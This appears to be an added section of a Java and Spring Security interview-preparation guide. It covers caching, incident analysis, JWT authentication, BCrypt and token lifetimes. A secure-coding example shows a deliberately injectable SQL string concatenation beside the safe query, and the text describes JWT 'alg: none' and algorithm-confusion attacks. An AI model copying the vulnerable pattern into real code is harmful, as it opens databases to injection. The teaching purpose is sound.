+| What I see | Likely cause | Fix |
+| GC threads are busy | Too little memory, or a leak | Fix the memory problem |
+| The same business method | Endless loop, or a loop inside a loop | Better algorithm or a map lookup |
+| Regular expression code | A pattern that backtracks badly | Simplify it, limit the input length |
+| JSON or logging | Very large objects, debug logging on | Smaller data, correct log level |
+| All request threads | Simply too much traffic | Scale out, limit the rate |
+
+While investigating, I would take the affected instance out of the load balancer **without restarting it**. A restart hides the evidence. Users continue on the other instances.
+
+In .NET, `dotnet-trace` and `dotnet-stack` do the same job.
+
+? Explain how you implemented caching to reduce database load.
+
+I use the **cache-aside** pattern, with Redis when several instances must share the cache.
+
+![Cache-aside: read and update](img/pa-24.jpg)
+
+```java
+@Cacheable(cacheNames = "taxRates", key = "#year")
+public TaxRate findRate(int year) {
+    return taxRateRepo.findByYear(year).orElseThrow();
+}
+
+@CacheEvict(cacheNames = "taxRates", key = "#rate.year")
+public void update(TaxRate rate) {
+    taxRateRepo.save(rate);
+}
+```
+
+| Good to cache | Not good to cache |
+| Tax rates, currencies, plan settings | A share balance during a transaction |
+| User roles, for a short time | Anything that must be exactly current |
+| Results of heavy reports | Data that is different on every request |
+
+Every entry has an **expiry time**, even when I also remove it on update. If the removal fails, the wrong value does not live forever.
+
+Two problems to know. A **cache stampede** is when a popular key expires and a thousand requests hit the database together. I solve it with `sync = true` in Spring, which works per instance, or with slightly random expiry times. And if **Redis is down**, the application must fall back to the database, slower but alive.
+
+? How did you prevent SQL injection, XSS, and CSRF attacks?
+
+| Attack | What happens | Main protection |
+| SQL injection | User input becomes part of the SQL | Parameterised queries |
+| XSS | User input runs as a script in someone's browser | Escape the output |
+| CSRF | Another site uses the logged-in user's cookie | CSRF token, SameSite cookie |
+
+**SQL injection:** I never join user input into SQL. JPA parameters and `PreparedStatement` send data separately from the command.
+
+```java
+// dangerous
+"select * from participant where name = '" + name + "'"
+
+// safe
+@Query("select p from Participant p where p.name = :name")
+List<Participant> findByName(@Param("name") String name);
+```
+
+**XSS:** React and Angular escape values by default, so the risk is in `dangerouslySetInnerHTML` or `innerHTML`. In older **JSP** pages I use `<c:out>`, because a plain `${name}` does not escape. A Content Security Policy header is a second layer.
+
+**CSRF:** it only matters when the browser sends the login automatically, as with a session cookie. For Struts and session-based pages I need CSRF tokens. For an API that uses a token in the `Authorization` header, the browser does not add it by itself, so this attack does not work.
+
+Around all of it: check input on the server, give the database user minimum rights, and scan dependencies in the pipeline. Questions 129 and 131 go deeper.
+
+? How did you implement secure communication between microservices?
+
+I protect three things: the connection, the identity of the caller, and what it is allowed to do.
+
+| Layer | Technique |
+| Connection | TLS on every call, even inside the network |
+| Who is calling | Mutual TLS, or OAuth 2.0 client credentials |
+| Which user it is for | JWT passed on and checked again |
+| What is allowed | Scopes and roles checked in each service |
+| Network | Private subnets, rules on which service may talk to which |
+| Secrets | A vault, changed regularly |
+
+A Spring Boot service becomes a **resource server** that checks every token with a few lines of configuration. It downloads the public key from the login server and verifies the signature locally, so there is no extra call for each request.
+
+In a larger Kubernetes system, a service mesh such as Istio can give mutual TLS between all services without touching the code.
+
+I implemented API authentication, authorization and role-based access to protect equity data, and the principle I kept is **minimum access**. The reporting service may read awards, but it has no permission to change them. Question 132 covers the token side in detail.
+
+? How did you handle sensitive customer information and data encryption?
+
+Equity compensation data includes names, tax identifiers, holdings and income, so I start by asking **do we need to store or show this at all?**
+
+| Where the data is | Protection |
+| Moving over the network | TLS 1.2 or higher |
+| On disk | Database encryption (TDE), encrypted storage and backups |
+| Very sensitive columns | Encrypted by the application with AES-256-GCM |
+| Passwords | Hashed with BCrypt or Argon2, **never encrypted** |
+| On screen | Masked, for example `***-***-789` |
+| In logs | Not written at all |
+| In test environments | Masked or generated data |
+| Keys | In a vault or KMS, separate from the data |
+
+The difference to explain is this. **Encryption** can be reversed with a key, so I use it for a tax number we must print on a form. **Hashing** cannot be reversed, so I use it for passwords.
+
+Technology is only half of it. The other half is access by role, a record of who viewed what, and deleting data when the legal period ends. The local privacy law applies too, so I would confirm the rules with the compliance team and not decide them alone.
+
+? How did you investigate and resolve intermittent API failures?
+
+Intermittent failures are hard because the system looks healthy when I check. So I look for a **pattern** first.
+
+| Pattern | What I suspect |
+| Only at certain times | A scheduled job, a backup, a traffic peak |
+| Only on one instance | Bad configuration or deployment there |
+| Only for some users | Their data or their role |
+| After a quiet period | A closed idle connection being reused |
+| Always at 30 or 60 seconds | A timeout in a proxy or load balancer |
+| When traffic is high | Connection pool or thread pool is full |
+| Random and never repeatable | A race condition, or a singleton holding request data |
+1. Group the failures by time, instance, endpoint and user.
+2. Take one failed request and follow its trace ID through all services.
+3. Compare it with a successful one.
+4. If there is not enough information, add targeted logs and wait for the next one.
+5. Reproduce it under load, fix it, then watch it for a week.
+
+Retries can hide the problem but do not fix it. I add them only after I know the cause and only for calls that are safe to repeat.
+
+We reduced production incidents by fixing recurring defects at the root and improving how issues were resolved, not by closing the same ticket every month.
+
+? Explain a critical production incident you handled and how you performed root-cause analysis.
+
+I would structure this answer in five parts, and I practise saying it in two minutes.
+
+![The life of a production incident](img/pa-25.jpg)
+
+| Part | What to say |
+| Situation | What failed, who was affected, how serious |
+| Action | How the team was organised, how service was restored |
+| Root cause | What really caused it, using the five whys |
+| Result | Time to recover, correct data confirmed |
+| Prevention | What changed so it cannot return |
+
+An example of **five whys**, using a made-up report failure:
+1. Why did the report fail? The job ran out of memory.
+2. Why? It loaded all participants at once.
+3. Why? The query had no limit.
+4. Why was it not noticed? The test database has only 200 participants.
+5. Why? We never tested with production volume. **This is the root cause.**
+
+The first fix is chunked reading. The real fix is a volume test in the pipeline.
+
+My own part in incidents has been application debugging, root-cause analysis and database validation and later coordinating production issue resolution. During an incident I follow one rule: **one person coordinates, one person investigates, one person informs the business**. The review afterwards looks at the process, not at who to blame.
+
+@8
+
+? Explain your role and responsibilities in your current project. What modules and components do you personally own?
+
+In my most recent role I was **Full Stack Developer and Technical Lead** on an equity compensation platform. It handles the shares that companies give to employees: grants, vesting, dividends, awards and the related tax reporting.
+
+My work had two sides:
+
+| As a developer | As a technical lead |
+| Business logic for grants, awards, dividends and vesting | Architecture and code reviews |
+| Tax calculation and the yearly tax reports | Sprint planning, estimates and task allocation |
+| REST APIs and Spring Boot services | Mentoring developers |
+| Authentication and role-based access | Release planning and deployment readiness |
+| Scheduled reports and exports | Production issue resolution |
+
+I finish with two results in numbers, for example how much faster the reports became and how many fewer incidents we had.
+
+I stay hands-on. I believe a technical lead who does not write code slowly loses the right to review it.
+
+? Explain your organization's hierarchy. Who is your reporting manager, technical lead, architect, project manager, and product owner?
+
+Everybody has to fill in this one alone. Here is a structure for about 30 seconds.
+A model answer: "I reported to the **[engineering manager / delivery manager]**. I was the technical lead for a team of **[number]** developers. For architecture decisions I worked with **[architect]**, and I took priorities from the **[product owner]**. The **[project manager]** looked after timelines and the client. QA and DevOps were **[in the team / shared]**."
+
+| Role | Responsible for | My contact with them |
+| Product owner | What to build and why | Clarify requirements |
+| Project manager | Time, budget, risks | Status and dependencies |
+| Architect | Overall technical direction | Design reviews |
+| Technical lead (me) | How we build it, code quality | Daily |
+| Reporting manager | People and careers | One-to-one meetings |
+
+You do not need to give people's names. Roles are enough, and more professional.
+
+? How do you participate in requirement analysis, sprint planning, estimation, and technical design discussions?
+
+I take part from the first discussion to the release.
+
+| Stage | What I do |
+| Requirement analysis | Ask questions, look for missing cases, write a technical specification |
+| Technical design | Prepare HLD and LLD, compare options, get them reviewed |
+| Estimation | Break the work into small tasks, estimate with the team |
+| Sprint planning | Agree on a realistic goal, assign work, check dependencies |
+| During the sprint | Remove blockers, review code |
+| End of sprint | Demo, then one improvement from the retrospective |
+
+In requirements I bring **examples, not opinions**. For vesting I would ask: "If an employee leaves on 14 March and the vesting date is 15 March, what do they get?" One question like that can save a week of rework.
+
+For estimates, I ask the person who will do the work, add testing and review time, and give a range if something is unknown. If it is too uncertain, I ask for a short investigation first.
+
+I have done this directly with client stakeholders, and have written the HLD and LLD documents for a migration.
+
+? Have you reviewed other developers' code or mentored junior developers? Explain a challenging code review scenario.
+
+Yes, both. I have led code reviews for Java and Spring Boot services, reviewed older Struts, JSP and Oracle code, and mentored developers through reviews and knowledge sharing.
+
+| In a review I check | A typical question |
+| Correctness | What happens with a null, a zero or a duplicate? |
+| Security | Is this record really owned by this user? |
+| Performance | Is there a query inside this loop? |
+| Transactions | What if step two fails? |
+| Readability | Will someone understand this in a year? |
+| Tests | Does a test fail if this logic is wrong? |
+
+**A challenging review** usually is not about the code but about disagreement. Suppose a developer calls a remote service inside a `@Transactional` method. It works in testing, so they do not want to change it. I would not simply reject it. I would show what happens when that service takes 30 seconds: the database connections are all held and the whole application stops. Then we move the call outside the transaction together.
+
+My style is to explain **why**, to separate "must fix" from "suggestion", to praise good work, and to talk directly when a comment thread gets long.
+
+? Describe a technical decision you made that improved project performance, maintainability, scalability, or business functionality.
+
+I would use the **report and export optimisation** on the equity platform, because I can show a result. I explain a decision in four steps.
+
+| Step | What I say |
+| Context | Scheduled reports and exports were slow and affected operations |
+| Options | Bigger server, rewrite the module, or optimise the existing workflow |
+| Decision | Optimise the workflow, because it had the lowest risk and cost |
+| Result | Less processing time (give the number), and reports ready earlier |
+
+Why not the others? A bigger server costs money every month and hides the problem. A full rewrite of tax-related reports carries a high risk of wrong figures. Improving the existing flow could be tested by comparing the old and new output line by line.
+
+**What I gave up:** the original design stayed, so there is a limit to how much faster it can become. If the volume grew several times, I would revisit a separate reporting database.
+
+I always mention what I gave up. A decision without a downside usually means it was not examined closely.
+
+@9
+
+? Explain how you implemented Spring Security in your project.
+
+On the equity compensation platform I implemented **API authentication, authorization and role-based access control**, because the data is sensitive: holdings, awards and tax details. There are two kinds of users, administrators and participants, and they must never see each other's functions or data.
+
+The setup in Spring Boot has four parts:
+1. A `SecurityFilterChain` bean says which URLs are public and which need a role.
+2. A login endpoint checks the password through the `AuthenticationManager`.
+3. A JWT filter reads the token on every later request and sets the current user.
+4. `@PreAuthorize` on service methods protects the business operations themselves.
+
+```java
+@Configuration
+@EnableWebSecurity
+@EnableMethodSecurity
+public class SecurityConfig {
+
+    @Bean
+    SecurityFilterChain api(HttpSecurity http, JwtAuthFilter jwtFilter) throws Exception {
+        return http
+            .csrf(csrf -> csrf.disable())      // the token is in a header, not in a cookie
+            .cors(Customizer.withDefaults())
+            .sessionManagement(s -> s.sessionCreationPolicy(SessionCreationPolicy.STATELESS))
+            .authorizeHttpRequests(auth -> auth
+                .requestMatchers("/api/auth/**").permitAll()
+                .requestMatchers("/api/admin/**").hasRole("ADMIN")
+                .anyRequest().authenticated())
+            .exceptionHandling(e -> e.authenticationEntryPoint(
+                new HttpStatusEntryPoint(HttpStatus.UNAUTHORIZED)))
+            .addFilterBefore(jwtFilter, UsernamePasswordAuthenticationFilter.class)
+            .build();
+    }
+
+    @Bean
+    PasswordEncoder passwordEncoder() { return new BCryptPasswordEncoder(12); }
+
+    @Bean
+    AuthenticationManager authenticationManager(AuthenticationConfiguration c) throws Exception {
+        return c.getAuthenticationManager();
+    }
+}
+```
+
+**Good to know:** Old tutorials extend WebSecurityConfigurerAdapter and use antMatchers and .and(). All of these are gone. Using the style above shows that your knowledge is current.
+
+? Explain the complete authentication and authorization flow in your Spring Boot application.
+
+There are two phases. **Login** happens once, and **authorization** happens on every request after that.
+
+![Login: from password to token](img/pa-27.jpg)
+
+**Phase 1, login**
+1. The user posts a username and password to `/api/auth/login`.
+2. The controller passes them to the `AuthenticationManager`.
+3. The `DaoAuthenticationProvider` loads the user and compares the password hash.
+4. If it matches, the server creates a JWT and returns it.
+
+**Phase 2, every request**
+1. The browser sends `Authorization: Bearer <token>`.
+2. The JWT filter checks the signature and expiry.
+3. It puts the user and the roles into the `SecurityContext`.
+4. The authorization rules decide. A user without the role gets **403**.
+5. The controller runs, and `@PreAuthorize` can check again at method level.
+
+The status codes are worth stating clearly. **401** means "I do not know who you are". **403** means "I know you, but you may not do this".
+
+? What is the difference between authentication and authorization?
+
+Authentication answers **who are you?** Authorization answers **what are you allowed to do?**
+
+| Point | Authentication | Authorization |
+| Question | Who are you? | What may you do? |
+| When | First | After authentication |
+| Based on | Password, token, OTP, certificate | Roles, permissions, ownership |
+| Failure | 401 Unauthorized | 403 Forbidden |
+| In Spring | `AuthenticationManager` | `AuthorizationManager`, `@PreAuthorize` |
+
+At an airport, my passport proves who I am, and my boarding pass decides which plane I may enter.
+
+In our application, a participant logging in is authentication. The rule that they can open only their own grants, and cannot reach the admin portal, is authorization.
+
+Most serious mistakes are in the second part. Login is usually built once and tested well. But a missing check on one endpoint is easy to overlook, and that is why **broken access control** is at the top of the OWASP list.
+
+? How does the Spring Security filter chain work?
+
+Every HTTP request passes through a **series of filters before it reaches my controller**. Each filter does one job, and any of them can stop the request.
+
+![The main filters, in order](img/pa-28.jpg)
+
+Technically, the servlet container calls one filter, the `DelegatingFilterProxy`. It hands over to Spring's `FilterChainProxy`, which picks the **first** `SecurityFilterChain` whose pattern matches the URL.
+
+| Filter | Its job |
+| `SecurityContextHolderFilter` | Prepares the place where the current user is stored |
+| `CorsFilter` | Handles requests from other origins |
+| `CsrfFilter` | Checks the CSRF token |
+| `UsernamePasswordAuthenticationFilter` | Handles the login form |
+| My JWT filter | Reads the token and sets the user |
+| `ExceptionTranslationFilter` | Turns security exceptions into 401 or 403 |
+| `AuthorizationFilter` | Makes the final decision, last in line |
+
+The order is the key. My JWT filter must run **before** the `AuthorizationFilter`, otherwise the user is still unknown when the decision is made.
+
+**Good to know:** To see the real order in your own application, set logging.level.org.springframework.security=TRACE in development. It solves most security problems in minutes.
+
+? Explain the role of SecurityFilterChain in Spring Security.
+
+`SecurityFilterChain` is a **bean that holds two things**: which requests it applies to, and which filters run for them. It is where all web security rules live.
+
+An application can have several chains. That is useful when parts of it work differently, such as JWT for the API and form login for older pages, which fits a platform that has both REST services and Struts screens.
+
+```java
+@Bean
+@Order(1)
+SecurityFilterChain apiChain(HttpSecurity http) throws Exception {
+    return http.securityMatcher("/api/**")
+        .sessionManagement(s -> s.sessionCreationPolicy(SessionCreationPolicy.STATELESS))
+        .csrf(csrf -> csrf.disable())
+        .authorizeHttpRequests(a -> a.anyRequest().authenticated())
+        .oauth2ResourceServer(o -> o.jwt(Customizer.withDefaults()))
+        .build();
+}
+
+@Bean
+@Order(2)
+SecurityFilterChain webChain(HttpSecurity http) throws Exception {
+    return http.authorizeHttpRequests(a -> a.anyRequest().authenticated())
+        .formLogin(Customizer.withDefaults())       // session and CSRF stay on
+        .build();
+}
+```
+
+Two rules about order. Only the **first matching chain** is used, so the more specific one must come first. And inside a chain, the first matching rule wins, so `anyRequest()` always goes last.
+
+? What is the purpose of AuthenticationManager?
+
+`AuthenticationManager` is the **entry point for checking a login**. It has one method, `authenticate()`. I give it an unverified username and password, and it either returns a verified `Authentication` with the user's roles or throws an exception.
+
+```java
+Authentication auth = authenticationManager.authenticate(
+    UsernamePasswordAuthenticationToken.unauthenticated(username, password));
+```
+
+It does not check the password itself. The standard implementation, `ProviderManager`, goes through a list of **providers** and asks each one: "can you handle this kind of login?"
+
+| Component | Role | Compare it to |
+| `AuthenticationManager` | Receives the request | Reception desk |
+| `AuthenticationProvider` | Really checks it | The specialist |
+| `UserDetailsService` | Loads the user | The records office |
+| `PasswordEncoder` | Compares the password | The person checking the signature |
+
+The benefit is that my login controller never changes. If the company adds LDAP later, I add a provider, and the manager starts using it.
+
+? Explain the role of AuthenticationProvider.
+
+`AuthenticationProvider` holds the **real logic for one kind of login**. It has two methods: `supports()` says which type it handles, and `authenticate()` does the check.
+
+| Provider | Checks against |
+| `DaoAuthenticationProvider` | Our own database, using `UserDetailsService` |
+| `LdapAuthenticationProvider` | The company directory |
+| `JwtAuthenticationProvider` | A bearer token in a resource server |
+| My own | Something special, such as a one-time password |
+
+```java
+@Component
+public class OtpAuthenticationProvider implements AuthenticationProvider {
+    private final OtpService otpService;
+    private final UserDetailsService users;
+
+    public OtpAuthenticationProvider(OtpService otpService, UserDetailsService users) {
+        this.otpService = otpService;
+        this.users = users;
+    }
+    @Override
+    public Authentication authenticate(Authentication auth) {
+        if (!otpService.isValid(auth.getName(), String.valueOf(auth.getCredentials())))
+            throw new BadCredentialsException("Invalid code");
+        UserDetails user = users.loadUserByUsername(auth.getName());
+        return new OtpAuthenticationToken(user, user.getAuthorities());
+    }
+    @Override
+    public boolean supports(Class<?> type) {
+        return OtpAuthenticationToken.class.isAssignableFrom(type);
+    }
+}
+```
+
+For a normal username and password I do **not** write my own. `DaoAuthenticationProvider` is well tested, and it even protects against small timing differences that reveal whether a username exists.
+
+**Good to know:** Declaring your own provider bean switches off Spring Boot's automatic one. If password login must also work, register both.
+
+? What is UserDetailsService, and how did you implement it?
+
+`UserDetailsService` has a single job: **find a user by username**. Its only method is `loadUserByUsername()`. It does not check the password. That is the provider's job.
+
+```java
+@Service
+public class AppUserDetailsService implements UserDetailsService {
+    private final UserRepository userRepo;
+
+    public AppUserDetailsService(UserRepository userRepo) { this.userRepo = userRepo; }
+
+    @Override
+    @Transactional(readOnly = true)
+    public UserDetails loadUserByUsername(String username) {
+        AppUser u = userRepo.findByUsernameWithRoles(username)
+            .orElseThrow(() -> new UsernameNotFoundException("User not found"));
+        return new AppUserPrincipal(u.getUsername(), u.getPasswordHash(),   // see question 94
+            u.getParticipantId(), u.isActive(), u.isLocked(), u.toAuthorities());
+    }
+}
+```
+
+Three details that show experience:
+- I load the roles **in the same query**. Otherwise I get a lazy loading error or an extra query on each login.
+- The user sees the same message for a wrong username and a wrong password, so nobody can find out which accounts exist. Spring does this by default.
+- The password hash never leaves the server, and is never written to a log.
+
+? What is the purpose of UserDetails in Spring Security?
+
+`UserDetails` is **Spring Security's own view of a user**. My database has an `AppUser` with many fields. Spring Security needs only a few of them, so this interface is the bridge.
+
+| Method | Meaning | Effect if false |
+| `getUsername()` | The login name |  |
+| `getPassword()` | The stored hash |  |
+| `getAuthorities()` | Roles and permissions |  |
+| `isAccountNonLocked()` | Not locked | `LockedException` |
+| `isEnabled()` | Active | `DisabledException` |
+| `isAccountNonExpired()` | Account still valid | `AccountExpiredException` |
+| `isCredentialsNonExpired()` | Password not too old | `CredentialsExpiredException` |
+
+I often extend it to carry the **participant ID**, because ownership checks need it:
+
+```java
+public class AppUserPrincipal extends User {
+    private final Long participantId;
+
+    public AppUserPrincipal(String name, String hash, Long participantId, boolean active,
+                            boolean locked, Collection<? extends GrantedAuthority> authorities) {
+        super(name, hash, active, true, true, !locked, authorities);
+        this.participantId = participantId;
+    }
+    public Long getParticipantId() { return participantId; }
+}
+```
+
+In a controller, `@AuthenticationPrincipal AppUserPrincipal me` gives me the current user directly.
+
+I do not make the JPA entity itself implement `UserDetails`. It mixes two concerns, and lazy loading can fail in unexpected places.
+
+? Explain how PasswordEncoder works. Why do we use BCrypt?
+
+A `PasswordEncoder` has two methods: `encode()` creates a hash when the user sets a password, and `matches()` compares at login. We **never decrypt** a password, because a hash cannot be reversed.
+
+BCrypt suits passwords for three reasons:
+
+| Property | Why it matters |
+| Random salt for each password | Two users with the same password get different hashes, so ready-made tables are useless |
+| Deliberately slow | Hardly noticeable for one login, very expensive for billions of guesses |
+| Adjustable cost | As computers get faster, I raise the number |
+
+```text
+$2a$12$R9h/cIPz0gi.URNNX3kh2OPST9/PgBkqquzi.Ss7KIUgO2t0jWMUW
+ |  |  |------- salt -------||------------ hash -----------|
+ |  cost 12 = 2^12 = 4,096 rounds
+ version
+```
+
+The salt is stored **inside the hash**, so no extra column is needed.
+
+SHA-256 is a good algorithm but wrong for passwords. It is fast, and speed helps the attacker.
+
+Two facts I would add. BCrypt uses only the first **72 bytes** of the input, so the length must be limited. And for a new system, OWASP now recommends **Argon2id** first. Spring supports both, and `DelegatingPasswordEncoder` lets us move users over gradually, at their next login.
+
+@10
+
+? Explain the complete JWT authentication workflow in your project.
+
+Here is the full picture, from login to a protected request:
+
+![The complete JWT workflow](img/pa-29.jpg)
+
+1. The user sends a username and password over HTTPS.
+2. The server checks them and creates a signed **access token**, valid for about 15 minutes, and a **refresh token**, valid for days.
+3. The browser sends the access token with each API call.
+4. The JWT filter checks the signature, the expiry and the issuer.
+5. It reads the user and the roles from the token and fills the `SecurityContext`.
+6. The authorization rules decide, and the controller answers.
+7. When the access token expires, the refresh token is used to get a new one.
+
+The main advantage is that the server is **stateless**. No session is stored, so any instance can answer any request, and scaling out is easy.
+
+The main disadvantage is that a token cannot easily be taken back before it expires. That is why access tokens are short-lived.
+
+? What happens internally when a user logs in with a username and password?
+
+Inside Spring Security, this is the chain of calls:
+1. The login controller creates an **unauthenticated** `UsernamePasswordAuthenticationToken`.
+2. It calls `authenticationManager.authenticate()`.
+3. `ProviderManager` finds a provider that supports this type: `DaoAuthenticationProvider`.
+4. The provider calls `userDetailsService.loadUserByUsername()`.
+5. It checks that the account is not locked, disabled or expired.
+6. It calls `passwordEncoder.matches(typed, storedHash)`.
+7. On success, it returns an **authenticated** object with the roles, and the typed password is erased.
+8. On failure, it throws `BadCredentialsException`, and the client gets 401.
+
+```java
+@PostMapping("/api/auth/login")
+public TokenResponse login(@Valid @RequestBody LoginRequest req) {
+    Authentication auth = authenticationManager.authenticate(
+        UsernamePasswordAuthenticationToken.unauthenticated(req.username(), req.password()));
+    return new TokenResponse(jwtService.createAccessToken(auth));
+}
+```
+
+Spring also publishes a success or failure **event**. I use those events to count failed attempts and to write the login audit, without touching the login code itself.
+
+The account status is checked **before** the password, and the expired password check comes **after** it. So only someone who knows the password learns that it has expired.
+
+? How is a JWT token generated after successful authentication?
+
+After a successful login I have an `Authentication` object. The token service turns it into claims and signs them. This example uses the JJWT library:
+
+```java
+@Service
+public class JwtService {
+    private final SecretKey key;
+
+    public JwtService(@Value("${app.jwt.secret}") String base64Secret) {
+        this.key = Keys.hmacShaKeyFor(Decoders.BASE64.decode(base64Secret));
+    }
+
+    public String createAccessToken(Authentication auth) {
+        Instant now = Instant.now();
+        return Jwts.builder()
+            .id(UUID.randomUUID().toString())
+            .issuer("equity-auth")
+            .subject(auth.getName())
+            .claim("pid", ((AppUserPrincipal) auth.getPrincipal()).getParticipantId())
+            .claim("roles", auth.getAuthorities().stream()
+                .map(GrantedAuthority::getAuthority).toList())
+            .issuedAt(Date.from(now))
+            .expiration(Date.from(now.plus(15, ChronoUnit.MINUTES)))
+            .signWith(key)
+            .compact();
+    }
+
+    public Claims parse(String token) {          // throws JwtException if anything is wrong
+        return Jwts.parser().verifyWith(key).requireIssuer("equity-auth").build()
+            .parseSignedClaims(token).getPayload();
+    }
+}
+```
+
+Internally, three things happen: the header and payload are converted to JSON and Base64URL encoded, a signature is calculated over both, and the three parts are joined with dots.
+
+The secret comes from a **vault**, not from the code. For HS256 it must have at least 256 bits, and JJWT refuses a shorter one.
+
+**Good to know:** Spring Security has its own JwtEncoder and JwtDecoder. In a new project I would look at those first, because they mean one library less.
+
+? Explain the three parts of a JWT token.
+
+A JWT has three parts, separated by dots: **header.payload.signature**.
+
+![The three parts of a JWT](img/pa-30.jpg)
+
+| Part | Contains | Protected how |
+| Header | The algorithm and token type | Readable, covered by the signature |
+| Payload | The claims: who, which roles, until when | Readable, covered by the signature |
+| Signature | Proof that nothing was changed | Needs the key to create |
+
+The first two parts are only **encoded, not encrypted**. Anyone who has the token can paste it into a decoder and read it. So the signature protects against **change**, not against **reading**.
+
+That is the most common misunderstanding about JWT, and it leads to a simple rule: nothing secret goes into the payload.
+
+? Explain the JWT header. What information does it contain?
+
+The header describes **how the token was signed**, so the receiver knows how to check it.
+
+```json
+{
+  "alg": "RS256",
+  "typ": "JWT",
+  "kid": "key-2026-12"
+}
+```
+
+| Field | Meaning |
+| `alg` | Signing algorithm, for example HS256 or RS256 |
+| `typ` | Type of token, normally JWT |
+| `kid` | Key ID: which key was used, needed when we change keys |
+
+The header comes from the client, so I must **not trust it blindly**. There are two well-known attacks:
+- **alg: none.** The attacker removes the signature and says that no algorithm was used. A careless library accepts it.
+- **Algorithm confusion.** The attacker changes RS256 to HS256 and signs with the public key, which everyone has.
+
+The protection is the same for both: the server **decides which algorithm is allowed** and rejects everything else. Current libraries do this when I give them a specific type of key.
+
+? Explain the JWT payload. What information do you store in it?
+
+The payload holds the **claims**, which are statements about the user and the token.
+
+```json
+{
+  "iss": "equity-auth",
+  "sub": "48213",
+  "aud": "equity-api",
+  "roles": ["ROLE_PARTICIPANT"],
+  "iat": 1798536600,
+  "exp": 1798537500,
+  "jti": "7f0c2c1e-5b0e-4a55-9a53-1c1d6b0f3a11"
+}
+```
+
+| Claim | Meaning |
+| `iss` | Who issued it |
+| `sub` | Who it is about, the user ID |
+| `aud` | Which API it is meant for |
+| `iat`, `exp` | Created at, expires at (seconds) |
+| `jti` | Unique token ID, useful for blocking it |
+| `roles` | Our own claim |
+
+**What I store:** the user ID, roles, and perhaps a client ID. Only what is needed to make a decision.
+
+**What I never store:** passwords, tax numbers, salary, share balances or anything personal. The payload can be read by anyone who has the token.
+
+I also keep it **small**, because it travels with every request. With hundreds of permissions, I would put only the roles in the token and look up the permissions on the server.
+
+? What is the JWT signature, and why is it required?
+
+The signature is the **seal** on the token. It proves two things: the token was issued by us, and nobody has changed it since.
+
+```text
+signature = HMAC-SHA256( base64url(header) + "." + base64url(payload), secretKey )
+```
+
+To check it, the server calculates the signature again from the header and payload it received, and compares. If a single character was changed, the result is completely different.
+
+Without a signature, any user could change `"roles": ["PARTICIPANT"]` to `"ADMIN"`, encode it again and become an administrator.
+
+It is important to know what it **does not** do:
+
+| The signature gives | The signature does not give |
+| Integrity: nothing was changed | Secrecy: the payload is readable |
+| Origin: we issued it | Protection if the token is stolen |
+
+A stolen token has a perfectly valid signature. For that problem I need HTTPS, short expiry times and safe storage.
+
+? How does the backend validate a JWT token on every request?
+
+A filter runs once for each request, before the authorization rules:
+
+```java
+@Component
+public class JwtAuthFilter extends OncePerRequestFilter {
+    private final JwtService jwtService;
+
+    public JwtAuthFilter(JwtService jwtService) { this.jwtService = jwtService; }
+
+    @Override
+    protected void doFilterInternal(HttpServletRequest req, HttpServletResponse res,
+                                    FilterChain chain) throws ServletException, IOException {
+        String header = req.getHeader(HttpHeaders.AUTHORIZATION);
+        if (header != null && header.startsWith("Bearer ")) {
+            try {
+                Claims claims = jwtService.parse(header.substring(7));
+                List<SimpleGrantedAuthority> roles = ((List<?>) claims.get("roles")).stream()
+                    .map(r -> new SimpleGrantedAuthority(r.toString())).toList();
+                AppUserPrincipal user = new AppUserPrincipal(claims.getSubject(), "",
+                    claims.get("pid", Long.class), true, false, roles);
+                SecurityContext context = SecurityContextHolder.createEmptyContext();
+                context.setAuthentication(UsernamePasswordAuthenticationToken
+                    .authenticated(user, null, roles));
+                SecurityContextHolder.setContext(context);
+            } catch (JwtException e) {
+                SecurityContextHolder.clearContext();     // stays anonymous, so 401 later
+            }
+        }
+        chain.doFilter(req, res);
+    }
+}
+```
+
+| Check | Rejects |
+| Three parts, readable | Damaged tokens |
+| Signature | Changed or fake tokens |
+| `exp` | Expired tokens |
+| `iss` | Tokens issued by another system (check `aud` too if you have several APIs) |
+
+All of this is done **in memory**, with no database call, which is why JWT is fast.
+
+In a new project I would replace this filter with Spring's **resource server** support, `oauth2ResourceServer(o -> o.jwt(...))`. It does the same with less code of our own.
+
+**Good to know:** Spring Boot also registers a @Component filter as a normal servlet filter, outside the security chain. A FilterRegistrationBean with setEnabled(false) prevents that.
+
+? Why do we need to repeatedly validate a JWT token for every API request?
+
+Because HTTP is **stateless**. The server does not remember the previous request, so each one must prove itself again. The token is the only proof there is.
+
+Four reasons in practice:
+1. The previous request may have gone to a **different server**.
+2. The token may have **expired** one second ago.
+3. Anyone can send a request directly with Postman. Coming from our web page proves nothing.
+4. Each endpoint needs different rights, and the roles come from the token.
+
+A session works in the same way, by the way. There, the server looks up the session ID on every request too. JWT only replaces a **lookup** with a **calculation**.
+
+| Point | Session | JWT |
+| Check per request | Look up in memory or Redis | Verify the signature |
+| State on the server | Yes | No |
+| Logout at once | Easy | Needs extra work |
+| Many servers | Needs a shared store | Works directly |
+
+Checking an HS256 signature takes a tiny fraction of a millisecond, so it is not a performance concern.
+
+? What happens if a JWT token is modified by the client?
+
+The request is **rejected with 401**. The signature no longer matches the content.
+
+Say a participant decodes the token, changes the role to ADMIN, encodes it again and sends it:
+
+![What happens to a modified token](img/pa-31.jpg)
+
+1. The server takes the changed header and payload.
+2. It calculates the signature with the real key.
+3. The result differs from the signature in the token.
+4. JJWT throws a `SignatureException`, no user is set, and the client receives 401.
+
+The attacker cannot produce a correct signature, because that needs the **secret key**, which never leaves the server.
+
+So changing a token only works if we made a mistake: a weak secret that can be guessed, accepting `alg: none`, or only **decoding** the token without **verifying** it. In JJWT and in Spring, I always use the method that verifies.
+
+I also log these events. One is probably a bug. Many from one address is someone testing us.
+
+@11
+
+? What is the difference between access token and refresh token?
+
+The access token **opens the door**. The refresh token is only used to **get a new access token**.
+
+| Point | Access token | Refresh token |
+| Purpose | Call APIs | Get a new access token |
+| Lifetime | Short, about 5 to 15 minutes | Long, days or weeks |
+| Sent to | Every API | Only the refresh endpoint |
+| Stored on the server | No | Yes, as a hash |
+| Can be cancelled | Not easily | Yes, delete it |
+| Form | Usually a JWT | Often just a random string |
+
+A hotel works in the same way. The access token is the room card that stops working at noon. The refresh token is my booking at reception, which gets me a new card. If something is wrong, reception cancels the booking.
+
+Together they solve a conflict. Security wants short tokens, and users do not want to log in every 15 minutes.
+
+? Why do we keep access tokens short-lived?
+
+Because an access token **cannot easily be taken back**. The server checks only the signature and the expiry, so a stolen token works until it expires. A short life limits the damage.
+
+| Lifetime | A stolen token works for | User experience |
+| 24 hours | Up to a whole day | Simple |
